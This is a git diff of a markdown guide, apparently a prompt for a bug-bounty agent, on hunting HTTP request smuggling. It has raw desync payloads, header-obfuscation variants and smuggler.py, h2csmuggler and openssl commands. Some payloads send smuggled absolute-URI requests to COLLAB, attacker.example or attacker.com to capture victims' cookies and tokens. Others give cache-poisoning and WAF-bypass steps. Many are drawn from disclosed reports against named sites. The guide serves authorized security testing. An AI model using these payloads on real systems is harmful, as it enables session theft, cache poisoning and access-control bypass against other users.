@@ -113,360 +113,375 @@ This agent works alongside the openswarm MCP server and WSTG methodology:
 
 ## Crown Jewel Targets
 
-HTTP request smuggling converts a *framing disagreement* between two HTTP
-implementations into the attacker's bytes becoming the **prefix of the next
-request on the same backend TCP/TLS socket**. That single primitive is the
-root of: request hijacking (redirect victims to attacker host), session/cookie
-theft (the victim's next request hands you its auth state), cache poisoning
-(poisoned response cached for ALL users), WAF/ACL bypass (smuggled internal
-path never seen by the front filter), and CSRF-token bypass + account linking
-on mass scale. Programs run CDN+origin, ALB, HAProxy, ATS, or Tomcat-in-front
-of-app stacks; the highest-value targets are those with a *front filter over an
-auth-heavy origin*.
+HTTP request smuggling (HTTP Desync) is the #1 "proxy parser disagreement" bug class: the front-end (CDN, load balancer, WAF, reverse proxy) and the back-end parse the **same** byte stream with different rules for where one request ends and the next begins. A crafted body boundary is interpreted two ways, poisoning a shared keep-alive socket so attacker bytes prefix onto the *next victim request* — or a victim response is replayed to the wrong client. When rewarded, this is almost always Critical (Slack #737140 9.3, Zomato #771666 9.8, Basecamp #867577/#919175 Critical, IBB #648434 9.8).
 
-**Highest-value targets:**
-- **CDN/ALB/HAProxy-fronted auth origins** — homepage, `/api/sessions`,
-  `/login`, any POST that ends a keep-alive connection with a `Set-Cookie` or a
-  302 Location; the moment a backend reuses a connection, a smuggled header
-  captures the next user's cookie. (Slack `slackb.com` `d` cookie bulk theft,
-  Zomato bulk `X-Access-Token` theft.)
-- **Absolute-URL builder origins** — apps that build URLs from `Host` or
-  `X-Forwarded-Host` (WordPress/Yoast, Rails). Load a poisoned Host and the
-  smuggled response re-emits that host in canonical URLs / script src, turning a
-  socket hijack into a **mass hijack of every visitor's browser** (Data.gov,
-  37signals).
-- **WAF/ACL front via slow proxy-behind** — any `Server: HAProxy/ATS/Apache` in
-  front of a Node/WEBrick/Tomcat origin that also enforces a deny-list for
-  `/admin` or `/flag`-style internal paths. Smuggling an intra-request `/flag`
-  defeats the ACL.
-- **Multi-Tenant SaaS** — `slackb.com`, `api.zomato.com`, `console.helium.com`,
-  `acronis.com` all paid out high for the CL.TE or TE.TE variant.
+**Highest-value chains:**
+- **Credential/session-token theft at scale** — smuggle a victim request to an attacker URL (via a 301/302 absolute-URI redirect) so the victim's `Cookie`/`Authorization`/`X-Access-Token` headers are forwarded to the attacker (Slack #737140, Zomato #771666, Basecamp #867577/#919175). Absolute-URI-capable backends (`GET https://host/ HTTP/1.1` → 301 Location) are the weapon.
+- **Web cache poisoning** — desync + smuggled `X-Forwarded-Host`/`X-Forwarded-Proto` → persistent poisoned cache entry serving attacker JS to everyone (Basecamp #919175, Fortmatic #753939).
+- **WAF / security-control bypass** — smuggled requests are invisible to the front-end WAF and often unlogged; bypass allowlists/rate-limits, reach internal paths (IBB #648434: "a perfect way of sending requests without notice, so a nice tool for SSRF exploits").
+- **Auth bypass via internal-path requests** — smuggle `GET /admin`/internal paths the front-end would 404/block.
+- **Request/response hijacking (poisoned socket)** — next user's response is the attacker's stored response.
+- **DoS** — the classic time-delay confirmation (backend waits ~30s for a chunk terminator → 504; H1 #713285).
 
-**2026 reality check:** RFC 9112 strict proxies (nginx ≥1.21, Caddy, Envoy ≥1.20,
-many CDNs) kill the *bare* CL.TE payload with `400`. Do not burn a day on
-`curl -X POST -H "CL:0" -H "TE: chunked"`. Instead open with the obfuscation bank:
-space-before-colon, tab-after-colon, duplicate-TE, obs-fold, LF/CR headers, then
-the H2.CL/H2.TE family. The highest-window class for CDN targets is still
-HTTP/2 downgrades because the H2 frames never survive to the origin 1.1 parser.
+**Highest-yield stacks:** CDN + keep-alive origin pairs (CloudFront+Apache/Nginx, Cloudflare+origin, ALB+Tomcat, F5/HAProxy+Jetty), API gateways that downgrade HTTP/2→HTTP/1.1 (Kong/Nginx/Envoy), endpoints that trust `X-Forwarded-*`, and vendors (Apache, Nginx, Varnish, HAProxy, Tomcat, Node.js llhttp, Squid, Jetty, Gin) via Internet Bug Bounty.
 
 ---
 
 ## Attack Surface Signals
 
-**Header-level fingerprints:**
 ```
-Server: HAProxy/ATS/Apache (v1.x or older mod_proxy)  → full CL.TE/TE.CL viable
-Server: nginx/Caddy/Envoy/ALB/Cloudflare/CloudFront     → H2.CL / H2.TE first, obfuscation bank second
-Server: Apache Tomcat + TLS offload                    → Tomcat trailer no-colon / CL client-side
-Server: rails/app (WEBrick Puma)                      → `Transfer-Encoding: AAAchunked` substring bug (WEBrick)
-Via: 1.1 <cdn> / X-Cache / Via 1.1 <edge> headers       → proxy-of-proxy ambiguity
+Connection: keep-alive | Via: 1.1 cloudfront | X-Cache: | Age: | X-Served-By | HTTP/2 h2 ALPN
+Front-end 400s on "Transfer-Encoding : chunked" (space before colon) but direct-to-origin behaves differently
+GET https://target/ HTTP/1.1 (absolute URI) returns 301/302 Location: -> credential-theft weapon
+Response reflects X-Forwarded-Host, or behavior changes with X-Forwarded-Proto: http
+App trusts X-Forwarded-For / X-Real-IP for IP allowlisting
+HTTP/2 to clients + HTTP/1.1 to origin (H2.CL/H2.TE surface)
+Malformed TE with space/tab before/after colon accepted (parser leniency)
 ```
-A 400 on any `Content-Length + Transfer-Encoding` twin you send is a strict
-proxy certainty — move to dialect bank before re-hand.
 
-**Methodology must-start signals**
-- HTTPS + HTTP/1.1 with `Connection: keep-alive` (backend re-use window).
-- Response has `Set-Cookie` and/or body that echoes request headers (Host,
-  X-Forwarded-Host, User-Agent) — the echo becomes your impact vehicle.
-- Different behaviour when the same request goes with `Content-Length` vs
-  `Transfer-Encoding: chunked` on the same endpoint.
-- An endpoint that makes an absolute base URL (`<link rel=canonical>`,
-  JSON-LD `ld+json`, redirect `Location`) — Host-echo rich.
-
-**Detection-stage run-list**
-1. `smuggler.py` / Burp HTTP Request Smuggler extension — auto CL.TE/TE.CL/TE.TE
-   char fuzz → parameterize guesses. On a 400/block: switch — track dialect bank.
-2. Manual "timing drop": `POST` `TE: chunked` then body `0\r\n\r\n` plus larger
-   hex → if the subsequent legitimate response is delayed same seconds, socket is
-   poisoned. (see Periscope pscp.tv #713285, twitter #715996)
-3. OOB sensitive, non-harm marker: `GET /smug-VERIFY-RANDOM` — a subsequent
-   victim request where that path appears / that responds means the request line
-   was prefixed into it (Data.gov example).
+**Behavioral signals:**
+- Time-delay confirmation success (~30s 504 on next pipelined request) = definitive desync (H1 #713285)
+- Smuggled `GET / HTTP/1.1\r\nX-Custom: 12345` reflection = desync witness
+- Collaborator hit from an absolute-URI payload = desync + redirect weapon confirmed
 
 ---
 
-## Step-by-Step Hunting Methodology (detect → confirm → exploit)
+## Step-by-Step Hunting Methodology
 
-1. **Fingerprint the stack** (`curl -sI`, response headers) → choose dialect family:
-   - strict-modern proxy → H2.CL / H2.TE + obfuscation bank
-   - HAProxy/ATS/Apache classic → full CL.TE/TE.CL/TE.TE matrix
-2. **Baseline a stable endpoint** — an endpoint that (a) supports POST, (b) returns a
-   `Set-Cookie` or query echo, (c) accepts `TE: chunked` without error.
-3. **Send width/framing probes** — CL.TE and TE.CL canonical + obfuscation-bank
-   variants, one per request. Observe *status code progression* (404↔200↔400 hinge);
-   a change in code/length/timing vs the clean baseline = pointer.
-4. **Confirm "prefix the next request":** send a smuggled request whose request line
-   carries a collab/UNIQUE marker (`GET https://collab/HTTPsm-x`) and a `Host` set
-   to a marker — then immediately send a genuine request on that same (keep-alive)
-   socket. If the genuine request response body contains the marker, or a 301 to
-   the collab, the desync is confirmed **without harming another user**.
-5. **Turn it into a victim-safe OOB** (no innocent users): drain the socket clean by
-   replaying the exact same bytes but with the smuggled `Host:` and `GET /` such that
-   the *swallowed* original request was your own victim loop. Record the
-   `Set-Cookie`/`Cookie:` stolen in collaborator.
-6. **Cache-poison pivot** — if the front-end caches, a 301 with attacker Location
-   on a cacheable URL persists (Basecamp). Confirm cache-echo on repeat request.
-7. **ACL-bypass pivot** — internal path `/admin/flag` — craft CL.TE so the smuggled
-   part is the internal URL the front denies.
-8. **Database it** — assign CVSS, WSTG test_id, evidence (repeater packets +
-   collaborator interactions) and file via `findings_add_vuln()`.
+### Phase 1 — Fingerprint the chain (read-only)
+```bash
+curl -sI https://target/   # Server, Via, Age, X-Cache, Connection
+# Probe the absolute-URI weapon: raw "GET https://collab.example/ HTTP/1.1" request line
+#   -> does the backend 301 to that host? If yes, any desync becomes credential theft
+# Check space/tab-before-colon TE handling (the #1 detection probe, H1 #737140/#753939)
+```
+
+### Phase 2 — Detect with dedicated tooling
+```bash
+# Burp extension (best-in-class): HTTP Request Smuggler — all variants, auto TE.TE probes,
+#   single-socket replay, built-in "Time delay" detection (20-30s delay to prove desync)
+# smuggler.py (defparam — used for Slack/Zomato)
+git clone https://github.com/defparam/smuggler.git && cd smuggler
+python3 smuggler.py -u https://target/            # full array, ~200 payloads
+python3 smuggler.py -u https://target/ -m GET --no-color 2>/dev/null | tee smuggler.out
+# Watch for: "CL.TE", "TE.CL", "TE.TE", "space1", "tabprefix1", "obf TE", timeouts
+# h2csmuggler (HTTP/2 CONNECT + h2c upgrade -> H2.CL/H2.TE)
+git clone https://github.com/assetnote/h2csmuggler.git && cd h2csmuggler
+go run ./cmd/h2csmuggler detect https://target/
+```
+
+### Phase 3 — Confirm with the time-delay technique (mandatory before reporting)
+```bash
+# CL.TE time-delay (single TCP socket, raw):
+# Request 1: CL says body=6 ("x=1\r\n0\r\n\r\n"); TE says chunked -> 0-byte body,
+#   leaving "x=1"+rest on the socket as the start of the NEXT request.
+# Request 2 (same connection) is then malformed/never answered -> ~30s timeout = confirmed.
+printf 'POST / HTTP/1.1\r\nHost: target\r\nTransfer-Encoding: chunked\r\nContent-Length: 6\r\n\r\n0\r\n\r\nGET /delay HTTP/1.1\r\nX: X\r\n' | timeout 40 openssl s_client -connect target:443 -servername target -quiet
+# expect: no 2nd response within ~30s / 504 Gateway Timeout after ~30s (H1 #713285 pattern)
+```
+
+### Phase 4 — Escalate (prove real impact without victim harm)
+```bash
+# Poisoned-socket credential theft: smuggle "GET https://COLLAB/desync/ HTTP/1.1\nX: X";
+#   send traffic; watch Collaborator for victim request with Cookie:/X-Access-Token headers.
+# Cache poisoning: smuggle X-Forwarded-Host: attacker + X-Forwarded-Proto: http; then normal GET;
+#   verify cache serves poisoned redirect to subsequent visitors (Basecamp #919175).
+# Auth/internal-path bypass: smuggle GET /admin/... past the WAF (IBB #648434 — unlogged).
+# X-Forwarded-For override: where app trusts proxy IP allowlist, smuggle X-Forwarded-For: <LB-IP>.
+# Only test against your own requests on a low-traffic path. Always re-verify ×3 fresh connections.
+```
 
 ---
 
 ## Payload & Detection Patterns
 
-**Canonical CL.TE (front CL, back TE):**
+**CL.TE (FE reads CL, BE reads TE):**
 ```http
 POST / HTTP/1.1
-Host: TARGET
+Host: target
 Content-Length: 4
 Transfer-Encoding: chunked
-
-0
-
-SMUGGLED_HEADER_LINE
-```
-
-**Canonical TE.CL:**
-```http
-POST / HTTP/1.1
-Host: TARGET
-Transfer-Encoding: chunked
-Content-Length: 4
 
 1
 A
-SMUGGLED_HEADER
+X
 ```
-(front uses `chunked`, back uses CL and stops at `4`, so the smuggled tail is the
-next request's prefix.)
 
-**Dialect-obfuscation bank** — get one byte of these into the header and most
-strict front/modern stacks begin to disagree:
-```
-Transfer-Encoding : chunked         # space-before-colon (slackb "space1")
-Transfer-Encoding:  chunked         # multi-space after colon
-Transfer-Encoding:\tchunked         # tab after colon (zomato "tabprefix")
-Transfer-Encoding: chunked
-Transfer-Encoding: foo              # "two TE" — 37signals TE.TE
-Transfer-Encoding: chunked, foo     # comma-joined second token
-Transfer-Encoding:\nchunked         # LF inside (Node obs-fold)
-Content-Length : 5                  # space-before-colon (Node)
-X-Abc:\rxTransfer-Encoding         # CR as header separator (Node #2001873)
-```
-Buffer-tune from `Content-Length` to match the smuggled-blob length so the sends
-are precise.
-
-**Endpoint echo that carries the exfil** — the "stolen victim" syntax:
+**Classic obfuscated-TE CL.TE from H1 #737140 (Slack) — space before colon:**
 ```http
-POST / HTTP/1.1
-Host: <FrontEnd>
-Content-Length: 51
-Transfer-Encoding: chunked
+GET / HTTP/1.1
+Transfer-Encoding : chunked        # FE ignores TE (space-before-colon), uses CL
+Host: slackb.com
+Content-Length: 83
 
 0
 
-GET https://COLLAB/d/ HTTP/1.1
-Host: COLLAB
+GET https://COLLAB/ HTTP/1.1
 X: X
 ```
-When a *target* user's request is the next on the socket, its Host/Cookie
-get sent to COLLAB (or the 302 Location carries it).
+
+**`tabprefix1` from H1 #771666 (Zomato) — tab after colon:**
+```http
+DELETE / HTTP/1.1
+Transfer-Encoding:	chunked          # TAB after colon: FE rejects TE, uses CL
+Host: api.zomato.com
+Content-Length: 51
+
+0
+
+GET /some/other/endpoint HTTP/1.1
+X-Ignore: X
+```
+
+**TE.CL from H1 #740037 (LINE admin):**
+```http
+POST / HTTP/1.1
+Host: admin-official.line.me
+Transfer-Encoding: chunked
+Content-Length: 4
+
+0
+
+X
+```
+
+**TE.TE from H1 #867577 (Basecamp) — duplicate TE:**
+```http
+POST /identity HTTP/1.1
+Host: launchpad.37signals.com
+Content-Length: 69
+Transfer-Encoding: chunked          # BE honors
+Transfer-Encoding: foo              # FE rejects, falls back to CL
+
+3
+x=1
+0
+
+GET / HTTP/1.1
+X-Forwarded-Host: attacker.com
+Foo: bar
+```
+
+**`Transfer-Encoding: identity` from H1 #919175 (Basecamp 2, cache poisoning):**
+```http
+POST /4618984/account HTTP/1.1
+Host: basecamp.com
+Content-Length: 144
+Transfer-Encoding: chunked
+Transfer-encoding: identity          # second TE=identity -> FE uses CL
+
+22
+_method=patch&account%5Bname%5D=BC
+0
+
+GET /x HTTP/1.1
+X-Forwarded-Host: enjv2g5042bg.x.pipedream.net
+X-Forwarded-Proto: http
+Foo: bar
+```
+
+**Space-before-colon TE → HMAC leak from H1 #753939 (Fortmatic):**
+```http
+GET /login HTTP/1.1
+Host: dashboard.fortmatic.com
+Content-Length: 5
+ Transfer-Encoding: chunked           # leading space on the TE line
+
+0
+```
+
+**CL.0 from H1 #1943608 (LinkedIn, 3rd-party CDN):**
+```http
+POST / HTTP/1.1
+Host: www.linkedin.com
+Content-Length: 0                     # FE forwards body anyway; BE ignores body
+
+GET https://attacker.example/ HTTP/1.1
+```
+
+**H2.CL / H2.TE (h2csmuggler):**
+```http
+:method: POST
+:scheme: https
+:path: /
+:authority: target
+content-length: 6
+
+0
+
+GET https://COLLAB/ HTTP/1.1
+```
+
+**Detection probe wordlist (verified reports + smuggler.py):**
+- `Transfer-Encoding: chunked` (baseline)
+- `Transfer-Encoding : chunked` (space before colon — Slack #737140 `space1`)
+- `Transfer-Encoding:\tchunked` (tab after colon — Zomato #771666 `tabprefix1`)
+- ` Transfer-Encoding: chunked` (leading space — Fortmatic #753939)
+- Duplicate TE with garbage second value (Basecamp #867577); `TE: chunked` + `TE: identity` (Basecamp #919175)
+- `Content-Length: 0` on a request carrying a body (CL.0 — LinkedIn #1943608)
+- `Connection: close<TAB>`, CR-only endings, obs-fold (Node.js #3723248, #1501679, #1524692)
+- Chunk extensions `5;foo=bar`, oversized chunk size, integer overflow (HAProxy CVE-2021-40346, Squid #758445)
+- `GET https://COLLAB/ HTTP/1.1` absolute-URI request line as the smuggled payload
+
+**Detection responses:**
+```
+# Confirmed: reproducible ~30s/504 delay on a fresh connection ×3 (raw CRLF request shown)
+# Confirmed: Collaborator header capture (Cookie/X-Access-Token) via absolute-URI weapon
+# Confirmed: poisoned cache entry served to a second, clean client
+# Confirmed: smuggled X-Custom marker reflected in a subsequent response
+```
+
+**Oracle rules:** 1) baseline a normal request on the same socket; 2) the oracle is a reproducible 30s/504 delay or a Collaborator hit on a fresh connection, ×3; 3) never claim from a single 200 — smuggling is probabilistic.
 
 ---
 
 ## Common Root Causes
 
-1. **Front-end terminates on `Content-Length`, back-end on `Transfer-Encoding`
-   (CL.TE)** — slackb, zomato, data.gov, acronis (space/tab-dialect variants).
-2. **Reverse CL.TE** — front TE, back CL (TE.CL).
-3. **TE-TE: two `Transfer-Encoding` headers resolved differently** — Node takes the
-   *first*, Rails/37signals takes the *last*; the second `foo` value knocks the front
-   into the CL path.
-4. **Whitespace (space/tab) before/after the colon** — one side drops the header,
-   the other parses it (space1, tabprefix, `Content-Length : 5`).
-5. **Header-line delimiter confusion** — `\n` vs `\r\n` vs `\r` as a separator;
-   CR→hyphen normalization (`Content[CR]Length` → `Content-Length`); non-CRLF
-   empty header value (`x:\nTransfer-Encoding`).
-6. **obs-fold multi-line TE values** — Node llhttp treats `TE: chunked` + newline,
-   `identity` differently than a fully RFC-compliant proxy (CVE-2022-32215).
-7. **Sub-string matcher for TE** — WEBrick `/chunked/io` regex accepts
-   `AAAchunkedBBB`; Node llhttp accepts `chunkedchunked` (CVE-2022-32214).
-8. **Chunk-extension handling** — llhttp ignores bytes after `;` until CR,
-   allowing a stray `\n` that ATS believes is end-of-chunk (#1238099).
-9. **Trailer section under Tomcat** — no-colon trailer lines or an oversized
-   trailer (>8190 bytes, IOException) cause "one request parses as two".
-10. **Client-side desync** (CL vs chunk arbitration at the browser) — a browser
-    de-syncs with the server and leaks a request past a keep-alive (Tomcat
-    CVE-2023-46589).
-11. **cURL toolchain gaps** — curl does not reject a TE+CL twin and `curl_add_custom_headers`
-    lacks CRLF validation → header injection → HRS + SSRF (#3249936, #3484431).
+1. **Parser disagreement between two HTTP components** — CDN/WAF parses stricter (RFC 7230: TE wins over CL, first valid TE wins, whitespace-before-colon = 400); backend parses leniently (accepts space/tab before colon, honors duplicate TE differently, chunk extensions/HTTP/0.9). Fix: enforce identical parsing semantics at every hop; reject ambiguous requests at the front.
+2. **Proxy forwarding raw attacker headers into the origin's request** (H2.CL/H2.TE) — the HTTP/2→HTTP/1.1 downgrader copies `content-length`/`transfer-encoding` instead of stripping/recomputing.
+3. **Load balancer/proxy config** (LINE #740037) — how the LB forwards requests (mangles TE, adds CL) causes the split.
+4. **Backend ignoring the request body** (CL.0, LinkedIn #1943608) — endpoints that never read the body leave bytes on the socket for the next request. Fix: consume the body or close the connection.
+5. **Cache layers keying on attacker-controlled `X-Forwarded-Host`/`X-Forwarded-Proto`** (Basecamp #919175, #867577) — desync → permanent cache poisoning. Fix: never trust forwarded headers from untrusted sources (`SetTrustedProxies` in Gin — CVE-2020-28483).
+6. **Lenient header parsing in libraries/servers** — whitespace-before-colon, CR-only endings, chunk extensions, header obfuscation (Squid #758445, Node.js CVE-2022-32213/14/15, Jetty/Pound via IBB #648434, Varnish CVE-2021-36740). Fix: bump versions.
+7. **Absolute-URI handling** (Slack #737140, Zomato #771666) — backend generates a 301 from an attacker-supplied absolute URI → the cookie-stealing weapon. Fix: validate/whitelist request-target absolute URIs.
 
 ---
 
 ## Bypass Techniques
 
-See the **dialect obfuscation bank** above — every entry is itself a front-end
-bypass for a modern/strict proxy:
-- **WAF/ACL (HAProxy/Apache)**: the benign-looking routes stay on the *visible*
-  host & URL; because the smuggled path is issued to the *origin*, not the WAF,
-  ACL bypass is inherent to any working desync slot.
-- **IP allowlists** — a frontend that applies ACL per source-IP lets the
-  *smuggled* header in because it is not the ACL-checked request.
-- **modern front / RFC-strict server**: hide the TE under a space/tab/LF fold and
-  let the strict proxy see the request as pure `Content-Length`.
-- **HTTP/2** — never send H1 raw CL+TE over TLS to an H2 ALB/CF; use h2csmuggler
-  and Burp H2 to carry the CL/TE into the 1.1 downgraded backend.
-
-### Operator fingerprint quick-check
-
-```bash
-curl -sI https://target/ | grep -iE "Server|Via|X-Cache"
-```
-- `nginx/1.21+`, `Caddy`, Envoy → CL.TE/TE.CL not viable; go H2 + obfuscation bank
-- `HAProxy`, Apache-Traffic-Server, older mod_proxy/ATS, Squid, Varnish → run
-  the full matrix
-- No Server header / CDN brand → assume hardened, run a single `space1` probe;
-  if it doesn't 400, dig deeper.
+- **Whitespace obfuscation of `Transfer-Encoding`:** `Transfer-Encoding : chunked`, `Transfer-Encoding\t: chunked`, leading-space TE, `Transfer-Encoding:\x0bchunked`, `Transfer-Encoding\r: chunked` (Squid #758445).
+- **Duplicate/conflicting TE:** `TE: chunked` + `TE: foo` (#867577); `TE: chunked` + `TE: identity` (#919175); case games `Transfer-encoding: identity`.
+- **Chunk-size/length overflow:** integer overflow on chunk size or Content-Length (HAProxy CVE-2021-40346, Nginx truncation, Squid #758445).
+- **Obs-fold / bad line endings:** fold with leading space, CR-only `\r` endings, `Connection: close<TAB>` (Node.js llhttp #3723248), CR-to-hyphen (#922597).
+- **Chunk extensions:** `Transfer-Encoding: chunked` with extensions `0;foo` ignored by one parser (Node.js #1238099, Tomcat CVE-2023-45648).
+- **HTTP/0.9 downgrade:** force a partial HTTP/0.9 response to make a parser ignore bytes (Jetty CVE-2017-7656, ATS CVE-2018-8004 via IBB #648434).
+- **Front-end rule-engine reintroduction:** hex escapes in Cloudflare Transform Rules `concat()` (#1478633), newlines in `host_header` Origin Rules (#1575912).
+- **Absolute-URI weaponization:** `GET https://COLLAB/ HTTP/1.1` in the smuggled payload converts desync into 301-driven credential redirect (Slack/Zomato).
+- **Header override for cache poisoning:** smuggled `X-Forwarded-Host: attacker` + `X-Forwarded-Proto: http` poisons cache keys (#919175) or spoofs trusted-client IP (Gin CVE-2020-28483).
 
 ---
 
 ## Gate 0 Validation
 
-The class has an abnormally high false-positive/misreport rate: a "time delta" in
-your own request stream is NOT proof of exploitation. Do not claim impact unless:
+Before reporting, demonstrate ALL THREE of these, reproduced on a fresh connection ×3:
 
-- **PoC names another client/session** — your craft must desync the socket such
-  that a *different client* (guest/unknown cookie) is what receives the poisoned
-  response, pasteable as evidence. Self-socket desync is not proof of a report-
-  able bug.
-- **Both a detect signal and a repeatable repro** — BOTH CL.TE and obfuscation runs
-  must be reproducible with a raw socket (netcat/openssl s_client) and baselined.
-- **collab/echo evidence** — you no longer need to demonstrate on live users;
-  a singleton-collab marker (`GET /${COLLAB}`) that appears in a clean-request
-  response is sufficient proof.
-- **Impact beats PoC** — you must show what victim data the disguised prefix can
-  capture — not "desync exists" but "when user N follows, attacker receives a
-  cookie/header/Host".
+1. **Raw CRLF request** showing the exact desync variant (CL.TE / TE.CL / TE.TE / H2.CL / H2.TE / CL.0) with the payload.
+2. **Reproducible ~30s/504 delay** (time-delay technique) — the backend waits for a chunk terminator that never comes.
+3. **Impact proof** — one of: Collaborator header capture (cookie/token theft), poisoned-cache before/after served to a second clean client, an internal-path request that returned a response the WAF would have blocked, or an `X-Forwarded-For`-override reaching an allowlisted-path admin endpoint.
+
+**NOT EXPLOITED (at most POTENTIAL):**
+- A desync detected but not confirmed by the delay technique or an impact proof
+- A single 200/response-difference (probabilistic false positive)
+- "Parsing differs" without showing an actual desync primitive
+- Only a library-version match with no live reproduction
+
+Severity guide: mass session/token theft, persistent cache poisoning, auth/internal-path bypass (Critical/High); WAF bypass + SSRF enabler (High); CL.0 mass redirect (High, e.g. LinkedIn 8.2); DoS via desync (Medium). IBB/vendor findings for parser bugs in Apache/Nginx/Tomcat/Node/Squid/HAProxy pay Critical.
 
 ---
 
 ## Real Impact Examples
 
-- **Slack (slackb.com)** — CL.TE with `Transfer-Encoding : chunked` (space1 dialect);
-  the smuggled `GET https://COLLAB/HTTP/1.1` was served to victims; the 301 Location
-  held the `d` cookie, leaking a victim's full session → mass account takeover.
-- **Zomato (api.zomato.com)** — CL.TE `Transfer-Encoding:\tchunked` + `GET /v2/...`
-  with `X-Access-Token` carried to COLLAB via Location; then `/v2/userdetails.json/<uid>`
-  read first/last name, phone, email at scale.
-- **Data.gov (labs.data.gov)** — CL.TE with `Host: collab`; the desynced response
-  body (WordPress/Yoast) had all canonical-URL / stylesheet / schema references
-  rewritten to the attacker host — **stored-XSS at scale** as the victim page
-  imports attacker-controlled resources.
-- **37signals (launchpad.37signals.com)** — TE.TE; `X-Forwarded-Host` was written
-  into a redirect; every visitor of `/signin` was sent (header + cookie) to
-  collab — capture with no interaction.
-- **Basecamp 2 / 37signals** — off-site 301 through a cache; **cache poisoning** of
-  the target URL for EVERY subsequent user until flush.
-- **Periscope/pscp.tv / twitter.com** — HTTP desync chained to a CSRF-bypass; any
-  victim's request was rewritten to perform a TWEET / link accounts under the
-  attacker's — mass ATO chained.
+**Scenario A — Mass account takeover via session-cookie theft (H1 #737140 Slack, Critical 9.3).** defparam found CL.TE on `slackb.com` via `Transfer-Encoding : chunked` (space before colon). Chain: desync → poisoned socket → victim request rewritten to `GET https://COLLAB/ HTTP/1.1` → backend 301 → Slack `d` session cookie forwarded to the attacker's Collaborator. 864 votes. Lesson: the absolute-URI redirect weapon is what turns a parser bug into Critical.
+
+**Scenario B — Bulk PII theft via X-Access-Token redirect (H1 #771666 Zomato, Critical 9.8).** `tabprefix1` CL.TE on `api.zomato.com` redirected victim requests (carrying `X-Access-Token`) to an attacker endpoint; token + `/v2/userdetails.json/<USERID>` = name/phone/email at bulk scale.
+
+**Scenario C — Unauthenticated visitor hijack via TE.TE (H1 #867577 Basecamp, Critical).** Duplicate `Transfer-Encoding` on `launchpad.37signals.com`: every ~6th visitor redirected to the attacker domain; a second smuggled storage request captured and stored visitors' `Cookie:`/session headers. No auth or interaction required.
+
+**Scenario D — Persistent cache poisoning from a desync (H1 #919175 Basecamp 2, Critical).** `Transfer-Encoding: identity` desync + `X-Forwarded-Host`/`X-Forwarded-Proto` override → persistent cache poisoning of Basecamp 2; attacker-controlled redirect of JS imports → keylogger + credential theft from the login page.
+
+**Scenario E — WAF-blind, unlogged requests to internal paths (IBB #648434, Critical 9.8).** regilero's multi-vendor corpus: smuggled requests bypass security filters, are not even logged, enable SSRF, and allow request/response mixing between users — "a perfect way of sending requests without notice."
+
+**Scenario F — Admin account takeover via TE.CL on the load balancer (H1 #740037 LINE, High).** `admin-official.line.me` TE.CL reached admin-only internal paths → takeover of LINE Official Account admins; LINE confirmed "widespread influence" and notified the LB vendor.
+
+---
 
 ## Disclosed Report Citations
 
-> H1 #-only. These are the extracted bodies of the REQUESTSMUGGLING category —
-> every public body in `~/h1reports/requestsmuggling/read/` is tied to a bullet
-> here. No fabricated IDs.
+Distilled from **43 verified H1 reports** and **32 verified CVEs** (18 direct NVD + 14 report-carried cluster). Every report verified via `hackerone.com/reports/{ID}.json` (public title) + the ajaysenr disclosed-reports mirror; every CVE via the NVD 2.0 API. No dollar amounts; unverifiable items in EXCLUDED.
 
-### Classic CL.TE / TE.TE, cookie exfil
-- **H1 #737140** — Slack (slackb.com) — CL.TE space-dialect `Transfer-Encoding : chunked`; the smuggled `GET https://COLLAB/` steals victim `d` cookie (session) via 301 + Host; ATO.
-- **H1 #771666** — Zomato (api.zomato.com) — CL.TE `Transfer-Encoding:\tchunked`; victim's `X-Access-Token` forwarded to COLLAB via redirect; mass PII via `/v2/userdetails.json/<uid>`.
-- **H1 #726773** — Data.gov (labs.data.gov) — CL.TE + Host-collab; stored-XSS at scale (Yoast canonicals / script tags on victim pages).
-- **H1 #866382** — Brave (publishers.basicattentiontoken.org) — CL.TE `Transfer-Encoding: chunked` + chunk `35` on `/registrations.json` — 200 vs 401 boundary.
-- **H1 #867952** — Helium console — CL.TE (`Transfer-Encoding: chunked` + 39 bytes, `api/sessions`) — post-auth route reached.
-- **H1 #1120982** — generic CL.TE with `GET https://<absolute-host>` absolute-form host swap → mass redirect.
-- **H1 #1063493** — Acronis (promosandbox.acronis.com) — CL.TE with tab-dialect `Transfer-Encoding\t:\tchunked`; body hex size mirrors the second POST request (93 bytes); changing `Host:` to attacker collab on `/sf` forces a **mass redirect of every user** to attacker-controlled host; `socat` 302 stand-in collab capture.
-- **H1 #1063627** — Acronis (consumer.acronis.com) — same CL.TE tab-dialect `/sf` Host-collab mass redirect (64-byte inner request); Burp Intruder + collab capture evidence.
-- **H1 #777651** — my.stripo.email — CL.TE with Host.
-- **H1 #643225** — Host-header only (Misdirected 421, defensive) — out-of-class non-find.
-- **H1 #526880** — backend **socket poisoning** — combined-route proxy regards `\n` (back) vs `\r\n` (front) as header end differently: parse `Fooz: bar\nTransfer-Encoding: chunked` → CL math (77) hidden behind LF linebreak → smuggled `GET` hijacks the next victim's response on the same socket (turbo-intruder, `requestsPerConnection=1`); unauthenticated, no-interaction mass redirect of **other users**.
+**Critical credential/session-theft & cache-poisoning reports (7):**
+- **#737140** — Slack: mass account takeovers, CL.TE on `slackb.com`, session-cookie theft — **Critical 9.3**.
+- **#771666** — Zomato/Eternal: bulk `X-Access-Token` theft, CL.TE on `api.zomato.com` — **Critical 9.8**.
+- **#867577** — Basecamp: unauth TE.TE on `launchpad.37signals.com`, every 6th visitor hijacked — **Critical**.
+- **#919175** — Basecamp: `Transfer-Encoding: identity` desync + `X-Forwarded-*` → persistent web cache poisoning — **Critical**.
+- **#753939** — Fortmatic/Magic: space-before-colon TE leaked AWS SigV4 HMAC signing material + error-page cache poisoning — Medium 6.5.
+- **#1943608** — LinkedIn: CL.0 on 3rd-party CDN → mass redirect without user interaction — High 8.2.
+- **#713285** — X/pscp.tv: request smuggling confirmed via 30s/504 time-delay — High.
 
-### TE.TE / double Transfer-Encoding
-- **H1 #867577** — 37signals launchpad — `Transfer-Encoding: chunked` + `Transfer-Encoding: foo` (TE.TE). Front inspects only the 2nd, falls into CL math; back takes the 1st (chunked).
-  `X-Forwarded-Host` rewrite on every victim request, stored.
-- **H1 #919175** — Basecamp 2 — TE.TE + `X-Forwarded-Host` off-site 301 — **cache
-  poison** on cached URLs.
-- **H1 #1002188** — Node & HAProxy 1.5.3 — Node accepts two `Transfer-Encoding` headers, takes the *first* (`chunked`) and ignores the second false value (`chunked-false`) → escaped GET `/flag` (HAProxy `path_beg -i /flag` deny) → TE.TE ACL bypass; full haproxy.cfg + app.js repro.
+**Auth bypass / internal-path reports (5):**
